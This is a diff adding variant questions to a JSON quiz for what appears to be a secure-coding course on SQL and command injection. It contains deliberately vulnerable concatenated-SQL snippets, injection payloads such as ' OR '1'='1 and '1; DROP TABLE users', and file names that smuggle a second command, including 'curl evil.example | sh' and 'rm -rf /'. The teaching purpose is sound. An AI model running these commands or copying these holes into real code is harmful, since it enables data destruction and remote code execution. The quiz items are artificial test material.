@@ -83,7 +83,35 @@
    "code": {
     "lang": "python",
     "src": "email = request.form[\"email\"]\nquery = \"SELECT * FROM users WHERE email = '\" + email + \"'\"\ndb.execute(query)"
-   }
+   },
+   "variants": [
+    {
+     "prompt": "What is wrong with this code?",
+     "choices": [
+      "The search text is glued into the SQL: injection",
+      "LIKE cannot search inside text",
+      "The query should use SELECT * instead",
+      "Nothing, it is safe"
+     ],
+     "code": {
+      "lang": "python",
+      "src": "term = request.args[\"q\"]\nsql = \"SELECT name FROM products WHERE name LIKE '%\" + term + \"%'\"\ndb.execute(sql)"
+     }
+    },
+    {
+     "prompt": "Which version of this query is safe?",
+     "choices": [
+      "db.execute(\"SELECT * FROM users WHERE id = ?\", (uid,))",
+      "db.execute(\"SELECT * FROM users WHERE id = \" + uid)",
+      "db.execute(f\"SELECT * FROM users WHERE id = {uid}\")",
+      "db.execute(\"SELECT * FROM users WHERE id = %s\" % uid)"
+     ],
+     "code": {
+      "lang": "python",
+      "src": "uid = request.args[\"id\"]\n# pick the safe query"
+     }
+    }
+   ]
   },
   {
    "kind": "qcm",
@@ -94,7 +122,27 @@
     "Nothing happens, the input is ignored",
     "The current user is logged out"
    ],
-   "explain": "The query becomes WHERE email = '' OR '1'='1', which is true for every row."
+   "explain": "The query becomes WHERE email = '' OR '1'='1', which is true for every row.",
+   "variants": [
+    {
+     "prompt": "An attacker types  1; DROP TABLE users  where an id is glued into the SQL. What could happen?",
+     "choices": [
+      "The users table could be deleted",
+      "The page only shows the user 1",
+      "The input is rejected by HTTP",
+      "Nothing, numbers are safe"
+     ]
+    },
+    {
+     "prompt": "Why does  ' OR '1'='1  return every row when glued into a WHERE clause?",
+     "choices": [
+      "It makes the condition always true",
+      "It deletes the WHERE clause",
+      "It logs in as the admin",
+      "It sorts the table"
+     ]
+    }
+   ]
   },
   {
    "kind": "qcm",
@@ -105,7 +153,27 @@
     "Limiting the length of the input",
     "Hiding the error messages"
    ],
-   "explain": "With placeholders, the database knows which part is code and which part is data. Escaping by hand always misses a case."
+   "explain": "With placeholders, the database knows which part is code and which part is data. Escaping by hand always misses a case.",
+   "variants": [
+    {
+     "prompt": "A colleague escapes quotes by hand to stop SQL injection. What is the better fix?",
+     "choices": [
+      "Use parameterized queries everywhere",
+      "Escape twice to be sure",
+      "Limit inputs to 20 characters",
+      "Hide the error messages"
+     ]
+    },
+    {
+     "prompt": "In a parameterized query, how does the database treat the value?",
+     "choices": [
+      "As data only, never as SQL code",
+      "As part of the SQL text",
+      "As a comment",
+      "As a table name"
+     ]
+    }
+   ]
   },
   {
    "kind": "compose",
@@ -128,13 +196,37 @@
    "kind": "vf",
    "prompt": "Using an ORM properly, without raw SQL built from input, protects against most SQL injection.",
    "isTrue": true,
-   "explain": "True: ORMs build parameterized queries. The danger comes back the moment you write raw SQL with concatenated input."
+   "explain": "True: ORMs build parameterized queries. The danger comes back the moment you write raw SQL with concatenated input.",
+   "variants": [
+    {
+     "prompt": "An ORM still allows injection if you build raw SQL strings from user input.",
+     "isTrue": true,
+     "explain": "True. The protection comes from parameters; raw queries built by concatenation are just as risky."
+    },
+    {
+     "prompt": "Using an ORM makes any raw SQL query built with + safe automatically.",
+     "isTrue": false,
+     "explain": "False. Raw SQL built by gluing input stays injectable, ORM or not."
+    }
+   ]
   },
   {
    "kind": "vf",
    "prompt": "Hiding SQL error messages from users fixes SQL injection.",
    "isTrue": false,
-   "explain": "False: it hides useful clues, which is good, but the query is still injectable. Attackers have blind techniques that need no error message."
+   "explain": "False: it hides useful clues, which is good, but the query is still injectable. Attackers have blind techniques that need no error message.",
+   "variants": [
+    {
+     "prompt": "Showing detailed SQL errors to visitors helps attackers explore an injection.",
+     "isTrue": true,
+     "explain": "True. Hide them in production, but fix the cause with parameterized queries."
+    },
+    {
+     "prompt": "A firewall that blocks the word SELECT fully prevents SQL injection.",
+     "isTrue": false,
+     "explain": "False. Filters are easy to bypass; parameterized queries remove the cause."
+    }
+   ]
   },
   {
    "kind": "qcm",
@@ -145,7 +237,27 @@
     "XSS",
     "CSRF"
    ],
-   "explain": "A name like x.png; curl evil.example | sh adds a second command. Use a list of arguments (subprocess.run with a list) and validate the name."
+   "explain": "A name like x.png; curl evil.example | sh adds a second command. Use a list of arguments (subprocess.run with a list) and validate the name.",
+   "variants": [
+    {
+     "prompt": "A file name like  photo.png; rm -rf /  is passed to a shell command. What is this attack?",
+     "choices": [
+      "Command injection",
+      "SQL injection",
+      "XSS",
+      "CSRF"
+     ]
+    },
+    {
+     "prompt": "Which approach avoids command injection when calling a program?",
+     "choices": [
+      "Pass arguments as a list, with no shell",
+      "Glue the input into one command string",
+      "Run the command as root",
+      "Put the input in quotes by hand"
+     ]
+    }
+   ]
   },
   {
    "kind": "qcm",
@@ -156,7 +268,27 @@
     "Only what anonymous visitors send",
     "Nothing that logged-in users send"
    ],
-   "explain": "Logged-in users can be attackers too, and any part of a request can be forged. Validate and parameterize everywhere."
+   "explain": "Logged-in users can be attackers too, and any part of a request can be forged. Validate and parameterize everywhere.",
+   "variants": [
+    {
+     "prompt": "Which of these can a user change before it reaches your server?",
+     "choices": [
+      "Cookies, headers, URL and form data",
+      "Only the text of form fields",
+      "Nothing once HTTPS is on",
+      "Only hidden fields"
+     ]
+    },
+    {
+     "prompt": "A price is sent in a hidden form field. What should the server do?",
+     "choices": [
+      "Look up the real price itself",
+      "Trust the hidden field",
+      "Round the price up",
+      "Ask the browser to check it"
+     ]
+    }
+   ]
   },
   {
    "kind": "bugline",
@@ -182,7 +314,27 @@
     "A shared admin account for the whole team",
     "The root account, with its password in the code"
    ],
-   "explain": "If an injection slips through, a limited account cannot drop tables or read everything. Least privilege again."
+   "explain": "If an injection slips through, a limited account cannot drop tables or read everything. Least privilege again.",
+   "variants": [
+    {
+     "prompt": "Why give the web app a database account with limited rights?",
+     "choices": [
+      "An injection then does less damage",
+      "Queries run much faster",
+      "It removes the need for passwords",
+      "It hides the tables from admins"
+     ]
+    },
+    {
+     "prompt": "Which right does a public blog app usually not need on its database?",
+     "choices": [
+      "Dropping tables",
+      "Reading posts",
+      "Inserting comments",
+      "Updating view counts"
+     ]
+    }
+   ]
   }
  ]
 }
